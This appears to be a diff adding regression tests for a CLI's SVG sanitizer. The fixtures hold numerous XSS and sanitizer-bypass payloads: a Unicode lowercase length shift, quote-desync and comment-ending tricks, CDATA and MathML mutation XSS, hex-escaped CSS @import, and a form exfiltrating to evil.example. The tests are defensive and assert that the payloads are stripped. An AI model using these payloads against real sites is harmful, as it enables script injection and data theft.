@@ -223,3 +223,129 @@ test("examples and templates subcommands export built-in examples and list avail
   assert.ok(seqLines.length >= 15);
   assert.ok(seqLines.every((t) => t.startsWith("sequence-")));
 });
+
+test("E2E and unit regression: sanitizeSvg defeats U+0130 style shift, quote desync, HTML5 comments, CDATA foreignObject, CSS hex @import, external URIs, SMIL, and <form>", async () => {
+  const { sanitizeSvg } = await import("../src/render.mjs");
+
+  // 1A. E2E CLI render with U+0130 ('İ') inside inline icon <svg><style>... causing toLowerCase() length shift
+  const e2eIconXssDsl = path.join(ws.root, "icon-u0130-xss.dsl");
+  const e2eIconXssOut = path.join(ws.root, "icon-u0130-xss-out");
+  const padI = "\u0130".repeat(40);
+  fs.writeFileSync(
+    e2eIconXssDsl,
+    [
+      "infographic list-grid-badge-card",
+      "data",
+      "  title Parser Differential Regression",
+      "  items",
+      "    - label Safe Item Label",
+      "      desc oncall=primary",
+      `      icon <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"><style>/*${padI}*/.a{fill:red}</style><script>alert(1)</script><meta http-equiv="refresh" content="0;url=https://evil.example"><circle cx="12" cy="12" r="10"/></svg>`
+    ].join("\n"),
+    "utf8"
+  );
+  const e2eRes = runCli(ws, ["render", e2eIconXssDsl, "--format", "svg,html", "--out", e2eIconXssOut]);
+  assert.equal(e2eRes.status, 0, `E2E icon SVG render failed: ${e2eRes.stderr}`);
+  for (const outFile of [
+    path.join(e2eIconXssOut, "icon-u0130-xss.svg"),
+    path.join(e2eIconXssOut, "index.html")
+  ]) {
+    const outText = fs.readFileSync(outFile, "utf8");
+    // Check outside the <pre class="dsl"><code> escaped block in index.html by checking unescaped tags
+    assert.doesNotMatch(outText, /<script\b/i, `Live <script> leaked in ${path.basename(outFile)}`);
+    assert.doesNotMatch(
+      outText,
+      /<meta\s+http-equiv="refresh"/i,
+      `Live meta-refresh leaked in ${path.basename(outFile)}`
+    );
+  }
+
+  // 1B. Unquoted quote desync + dirty closing tag attributes + end-tag quoted '>' desync + MathML mXSS
+  for (const desyncPayload of [
+    '<svg></g a=1"><script>alert(1)</script><b a="></svg>',
+    '<svg><b a=1"><script>alert(1)</script><b a="></svg>',
+    '<svg><script>1</script a="><b x=\'"><script>alert(1)</script><i y=\'\'></svg>',
+    '<svg><math><mtext><script>alert(1)</script></mtext></math></svg>'
+  ]) {
+    const desyncOut = sanitizeSvg(desyncPayload);
+    assert.doesNotMatch(desyncOut, /<script\b/i);
+    assert.doesNotMatch(desyncOut, /alert\(1\)/i);
+    assert.doesNotMatch(desyncOut, /<math\b/i);
+  }
+
+  // 1C. HTML5 abrupt-closed comments <!--> / <!---> and --!> comment endings
+  for (const commentPayload of [
+    "<svg><!--><script>alert(1)</script>--></svg>",
+    "<svg><!---><script>alert(1)</script>--></svg>",
+    "<svg><!-- --!><script>alert(1)</script> --></svg>"
+  ]) {
+    const cleanedComment = sanitizeSvg(commentPayload);
+    assert.doesNotMatch(cleanedComment, /<script\b/i);
+    assert.doesNotMatch(cleanedComment, /alert\(1\)/i);
+    assert.equal(cleanedComment.includes("<!--"), false);
+  }
+
+  // 1D. CDATA inside HTML namespace <foreignObject><div>
+  const cdataPayload =
+    '<svg><foreignObject><div><![CDATA[><script>alert(1)</script><meta http-equiv="refresh" content="0;url=https://evil.example">]]></div></foreignObject></svg>';
+  const cleanedCdata = sanitizeSvg(cdataPayload, { inline: true });
+  assert.doesNotMatch(cleanedCdata, /<script\b/i);
+  assert.doesNotMatch(cleanedCdata, /<meta\b/i);
+  assert.equal(cleanedCdata.includes("<![CDATA["), false);
+
+  // 2. Strict offline URI whitelist, CSS backslash hex @\49 mport, SMIL, and <form>
+  const png1x1 =
+    "data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mNk+A8AAQUBAScY42YAAAAASUVORK5CYII=";
+  const strictPolicyInput = [
+    '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 200 100">',
+    '  <style>@\\49 mport "https://evil.example/hex.css"; @im/**/port url("https://evil.example/c.css"); .ok{fill:url(#grad-1);background:url("https://evil.example/bg.png")}</style>',
+    '  <feImage href="https://evil.example/fe.png"/>',
+    '  <use xlink:href="https://evil.example/sprite.svg#icon"/>',
+    '  <image href="relative-leak.svg" width="10" height="10"/>',
+    `  <image href="${png1x1}" width="1" height="1"/>`,
+    '  <use href="#local-icon"/>',
+    '  <animate attributeName="x" from="0" to="50"/>',
+    '  <set attributeName="opacity" to="0"/>',
+    '  <foreignObject width="100" height="50">',
+    '    <div><form action="https://evil.example/collect"><input name="t"/><button>Send</button></form><span>oncall=primary</span></div>',
+    "  </foreignObject>",
+    "</svg>"
+  ].join("\n");
+
+  const strictOut = sanitizeSvg(strictPolicyInput);
+  assert.doesNotMatch(strictOut, /evil\.example/i);
+  assert.doesNotMatch(strictOut, /relative-leak\.svg/i);
+  assert.doesNotMatch(strictOut, /@import/i);
+  assert.doesNotMatch(strictOut, /@\\49/i);
+  assert.doesNotMatch(strictOut, /<form\b/i);
+  assert.doesNotMatch(strictOut, /<input\b/i);
+  assert.doesNotMatch(strictOut, /<button\b/i);
+  assert.doesNotMatch(strictOut, /<animate\b/i);
+  assert.doesNotMatch(strictOut, /<set\b/i);
+  assert.ok(strictOut.includes('href="#local-icon"'));
+  assert.ok(strictOut.includes(`href="${png1x1}"`));
+  assert.ok(strictOut.includes("oncall=primary"));
+});
+
+test("E2E CLI render with 'icon rocket' blocks remote lookup silently with empty stderr and 0 stack traces", () => {
+  const rocketDsl = path.join(ws.root, "rocket-icon.dsl");
+  const rocketOut = path.join(ws.root, "rocket-icon-out");
+  fs.writeFileSync(
+    rocketDsl,
+    [
+      "infographic list-grid-badge-card",
+      "data",
+      "  title Offline Icon Fallback Check",
+      "  items",
+      "    - label Launch Stage",
+      "      desc Zero network leak and clean stderr",
+      "      icon rocket"
+    ].join("\n"),
+    "utf8"
+  );
+
+  const res = runCli(ws, ["render", rocketDsl, "--format", "svg,html", "--out", rocketOut]);
+  assert.equal(res.status, 0, `Expected exit 0 on icon rocket, got ${res.status}: ${res.stderr}`);
+  assert.equal(res.stderr, "", `Expected completely empty stderr on offline icon block, got:\n${res.stderr}`);
+  assert.ok(fs.existsSync(path.join(rocketOut, "rocket-icon.svg")));
+});
